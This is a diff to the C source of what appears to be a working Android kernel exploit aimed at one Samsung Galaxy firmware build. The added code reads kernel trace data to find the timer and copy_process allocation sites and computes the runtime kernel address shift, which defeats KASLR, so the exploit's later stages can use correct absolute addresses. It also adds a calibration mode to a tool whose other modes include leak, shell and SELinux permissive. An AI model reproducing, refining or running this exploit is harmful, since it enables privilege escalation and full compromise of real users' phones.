@@ -1477,6 +1477,107 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
     return found;
 }
 
+/*
+ * BZK6 has been observed with the same Image's timer site at a different
+ * runtime offset even though its command line says nokaslr.  A timer-site
+ * vote alone must never rebase the endgame's absolute addresses: independently
+ * check the copy_process allocation site in the same trace window first.
+ * This path is limited to the exact reviewed Galaxy profile and refuses
+ * ambiguous sites, mismatched shifts, or a shift outside the kernel window.
+ */
+static int bzk6_profile(void)
+{
+    return g_cfg.samsung_mode && !strcmp(g_device, "m3q") &&
+           !strcmp(g_kernel,
+                   "6.12.69-android16-6-p342046c-abogkiS948QOPS1BZK6-4k") &&
+           STATIC_TIMER_SITE == 0xffffffc0804de07cULL &&
+           COPY_PROCESS_LOW21 == 0x124584ULL;
+}
+
+static int rebase_bzk6_sites(const unsigned char *b, size_t n, int pid,
+                             int made)
+{
+    unsigned long long timer_site = 0, task_site = 0;
+    unsigned long long sites[32] = {0};
+    int counts[32] = {0};
+    int nsites = 0, timers = 0, runner_up = 0, tasks = 0;
+    long long slide;
+    unsigned long long expected_task;
+
+    for (size_t i = 8; i + 40 <= n; i += 4)
+    {
+        unsigned long long site, ptr, req, alloc;
+
+        if (u32(b, i - 4) != (unsigned)pid)
+            continue;
+        site = u64(b, i);
+        ptr = u64(b, i + 8);
+        req = u64(b, i + ALLOC_REQ_OFF);
+        alloc = u64(b, i + ALLOC_REQ_OFF + 8);
+        if (!is_kernel_ptr(site) || site < LINEAR_MAX ||
+            !is_kernel_ptr(ptr))
+            continue;
+        if (req == TIMER_ALLOC && alloc == TIMER_ALLOC)
+        {
+            int k;
+
+            for (k = 0; k < nsites; k++)
+                if (sites[k] == site)
+                    break;
+            if (k == nsites && nsites < 32)
+                sites[nsites++] = site;
+            if (k < nsites)
+                counts[k]++;
+        }
+        if (req == TASK_ALLOC_BYTES && alloc == TASK_ALLOC_BYTES)
+        {
+            if (task_site && site != task_site)
+                return 0;
+            task_site = site;
+            tasks++;
+        }
+    }
+    for (int k = 0; k < nsites; k++)
+    {
+        if (counts[k] > timers)
+        {
+            runner_up = timers;
+            timers = counts[k];
+            timer_site = sites[k];
+        }
+        else if (counts[k] > runner_up)
+            runner_up = counts[k];
+    }
+    if (!timer_site || timers < made / 2 || timers < runner_up * 4 ||
+        !task_site || tasks < 1)
+    {
+        logf("[-] BZK6 site vote incomplete: timer=%#llx count=%d next=%d "
+             "task=%#llx count=%d\n", timer_site, timers, runner_up,
+             task_site, tasks);
+        return 0;
+    }
+    slide = timer_site >= STATIC_TIMER_SITE
+            ? (long long)(timer_site - STATIC_TIMER_SITE)
+            : -(long long)(STATIC_TIMER_SITE - timer_site);
+    if (!slide || slide < -0x1000000LL || slide > 0x1000000LL ||
+        (slide & 0xffffLL))
+        return 0;
+    expected_task = ((long long)COPY_PROCESS_LOW21 + slide) & 0x1fffffULL;
+    if ((task_site & 0x1fffffULL) != expected_task)
+    {
+        logf("[-] BZK6 timer shift=%#llx but task site=%#llx does not "
+             "match expected low21=%#llx\n", slide, task_site,
+             expected_task);
+        return 0;
+    }
+    g_cfg.timer_site_low21 = timer_site & 0x1fffffULL;
+    g_cfg.copy_process_low21 = expected_task;
+    logf("[+] BZK6 runtime text shift=%#llx timer=%#llx (%d) "
+         "task=%#llx (%d); both sites agree\n", slide, timer_site,
+         timers, task_site, tasks);
+    return 1;
+}
+
 
 
 struct page_pair
@@ -1888,6 +1989,15 @@ static unsigned long long calibrate_base(unsigned char *raw)
             break;
         made++;
     }
+    if (bzk6_profile())
+    {
+        pid_t child = fork();
+
+        if (child == 0)
+            _exit(0);
+        if (child > 0)
+            waitpid(child, NULL, 0);
+    }
     usleep(3000);
     trace_stop();
     n = read_cpu(g_cpu, raw, 32u << 20);
@@ -1904,6 +2014,9 @@ static unsigned long long calibrate_base(unsigned char *raw)
         int have_si = slabinfo_geometry(&si_order, &si_size, &si_obj,
                                         &si_per) == 0;
 
+        if (c == 0 && bzk6_profile() &&
+            rebase_bzk6_sites(raw, (size_t)n, me, made))
+            c = scan_timer_allocs(raw, (size_t)n, me, ptrs, 512, &site0);
         if (c == 0)
             explain_timer_scan(raw, (size_t)n, me);
 
@@ -4030,7 +4143,7 @@ static void print_usage(const char *argv0)
 {
     fprintf(stderr,
             "usage: %s --conf <conf> [--protocol N] [--samsung] [--force]"
-            " [ids|leak|shell|fake|permissive] [target|selfcheck|probe|cpu N]\n",
+            " [ids|calibrate|leak|shell|fake|permissive] [target|selfcheck|probe|cpu N]\n",
             argv0 ? argv0 : "timer");
 }
 
@@ -4067,7 +4180,7 @@ static void old_app_notice(int app_protocol)
 int main(int argc, char **argv)
 {
     unsigned char *raw;
-    int shell_mode = 0, leak_only = 0, ids_only = 0;
+    int shell_mode = 0, leak_only = 0, ids_only = 0, calibrate_only = 0;
     const char *conf_path = NULL, *mode = NULL;
     int app_protocol = 0;
     int argi = 1;
@@ -4151,6 +4264,8 @@ int main(int argc, char **argv)
             g_selinux_target = 1;
         else if (!strcmp(mode, "ids"))
             ids_only = 1;
+        else if (!strcmp(mode, "calibrate"))
+            calibrate_only = 1;
         else if (!strcmp(mode, "probe"))
             g_probe = 1;
         else if (!strcmp(mode, "fake"))
@@ -4181,11 +4296,11 @@ int main(int argc, char **argv)
             return 1;
         }
         if (!g_fake_stage && !g_selinux_target && !g_probe && !leak_only &&
-            !ids_only && !(mode && (!strcmp(mode, "target") ||
+            !ids_only && !calibrate_only && !(mode && (!strcmp(mode, "target") ||
                                     !strcmp(mode, "selfcheck"))))
         {
             fprintf(stderr, "[-] --samsung supports "
-                    "fake|permissive|leak|probe|ids|target|selfcheck\n");
+                    "fake|permissive|leak|probe|ids|calibrate|target|selfcheck\n");
             return 1;
         }
     }
@@ -4260,6 +4375,11 @@ int main(int argc, char **argv)
     {
         logf("[-] base calibration failed\n");
         return 1;
+    }
+    if (calibrate_only)
+    {
+        logf("[calibrate] ok base=%#llx slide=%#llx\n", g_base, g_slide);
+        return 0;
     }
     prefill_timers(PREFILL_TIMERS);
 
